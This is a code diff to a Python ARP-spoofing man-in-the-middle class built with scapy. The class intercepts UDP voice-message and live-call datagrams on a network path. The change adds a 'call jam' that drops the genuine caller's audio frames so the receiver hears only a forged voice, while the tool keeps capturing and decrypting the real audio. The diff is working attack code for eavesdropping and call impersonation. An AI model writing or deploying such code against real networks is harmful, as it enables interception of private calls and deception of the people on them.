@@ -29,14 +29,15 @@ class ArpSpoofer:
 
     def __init__(self, sender_ip: str, receiver_ip: str, port: int, on_payload,
                  log=None, iface: str | None = None, is_blocking=None,
-                 call_port: int | None = None, on_call_payload=None):
+                 call_port: int | None = None, on_call_payload=None, call_is_blocking=None):
         self.sender_ip = sender_ip
         self.receiver_ip = receiver_ip
         self.port = int(port)
         self.on_payload = on_payload          # on_payload(data: bytes, src) per captured MESSAGE datagram
         self.call_port = int(call_port) if call_port else None
         self.on_call_payload = on_call_payload  # on_call_payload(data, src) per captured LIVE-CALL datagram
-        self.is_blocking = is_blocking or (lambda: False)   # jam: drop the victim's relayed voice
+        self.is_blocking = is_blocking or (lambda: False)         # message jam: drop the victim's voice
+        self.call_is_blocking = call_is_blocking or (lambda: False)  # call jam: drop the real live call
         self.log = log or (lambda m, level="info": print(f"[ARP] {m}"))
         self.iface = iface
         self._running = False
@@ -141,38 +142,37 @@ class ArpSpoofer:
 
     def _relay_one(self, pkt) -> None:
         from scapy.all import IP, UDP
-        voice = None
+        voice = call = None
         try:
-            if pkt.haslayer(UDP) and self.port in (pkt[UDP].dport, pkt[UDP].sport):
+            if pkt.haslayer(UDP):
+                dports = (pkt[UDP].dport, pkt[UDP].sport)
                 payload = bytes(pkt[UDP].payload)
-                if payload:
-                    voice = (payload, (pkt[IP].src, pkt[UDP].sport))
+                if payload and self.port in dports:
+                    voice = (payload, (pkt[IP].src, pkt[UDP].sport))     # a MESSAGE voice datagram
+                elif payload and self.call_port is not None and self.call_port in dports:
+                    call = (payload, (pkt[IP].src, pkt[UDP].sport))      # a LIVE-CALL datagram
         except Exception:
             pass
-        # Relay the frame on - UNLESS we are jamming and this is the victim's voice: we are in the
-        # path, so NOT forwarding is the jam (cleaner than flooding, which the hotspot drops). Key
-        # exchange and every non-voice frame are always relayed, so the link itself stays up.
-        if not (voice is not None and self.is_blocking()):
+        # Jamming = NOT forwarding the victim's audio (we are in the path, so dropping IS the jam -
+        # cleaner than flooding, which the hotspot drops). A message-voice jam drops message voice;
+        # a call jam drops the real sender's live-call frames so the receiver hears only the MITM's
+        # forgery. Key exchange and every other frame are always relayed, so the link stays up.
+        drop = (voice is not None and self.is_blocking()) or (call is not None and self.call_is_blocking())
+        if not drop:
             try:
                 self._l2.send(pkt)
             except Exception:
                 pass
-        # Always capture the voice for the MITM, even while jamming - it reads the message the
-        # receiver is being denied, and shows it as a BLOCKED intercept.
+        # Always capture for the MITM, even while jamming - it reads what the receiver is denied (and,
+        # for a call, must keep decrypting the real audio to re-voice it).
         if voice is not None:
             try:
                 self._iq.put_nowait(voice)
             except queue.Full:
                 pass                          # drop the intercept copy, never the relay decision
-        # Live-call frames (UDP call_port) are relayed too (Phase B1 is passive) and a copy is handed
-        # to the call interceptor. Light traffic (~33/s) so a quick hand-off here is fine. Phase B2
-        # will add drop-while-jamming here, mirroring the message voice above.
-        if self.call_port is not None and self.on_call_payload is not None:
+        if call is not None and self.on_call_payload is not None:
             try:
-                if pkt.haslayer(UDP) and self.call_port in (pkt[UDP].dport, pkt[UDP].sport):
-                    cp = bytes(pkt[UDP].payload)
-                    if cp:
-                        self.on_call_payload(cp, (pkt[IP].src, pkt[UDP].sport))
+                self.on_call_payload(*call)
             except Exception:
                 pass
 
